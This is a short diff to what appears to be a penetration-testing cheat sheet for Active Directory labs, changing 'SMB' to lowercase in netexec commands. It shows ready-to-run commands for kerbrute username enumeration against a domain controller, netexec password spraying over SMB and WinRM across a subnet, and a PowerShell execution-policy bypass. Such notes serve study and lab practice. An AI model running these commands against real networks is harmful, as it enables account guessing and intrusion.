@@ -153,9 +153,9 @@ or  when you don't have user info
 kerbrute  -domain hokkaido-aerospace.com -dc-ip 192.168.184.40 -users /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt -t 100
 
 #### Use username, password or hash info
-netexec SMB 192.168.1.0-28 -u username -p password --continue-on-success
+netexec smb 192.168.1.0-28 -u username -p password --continue-on-success
 netexec winrm 192.168.1.0-28 -u username -p password --local-auth
-netexec SMB 192.168.1.0-28 -u ~/file_containing_usernames -p ~/file_containing_passwords 
+netexec smb 192.168.1.0-28 -u ~/file_containing_usernames -p ~/file_containing_passwords 
 
 #### must run in a domain user. otherwise it will output error msg.
 powershell -ep bypass
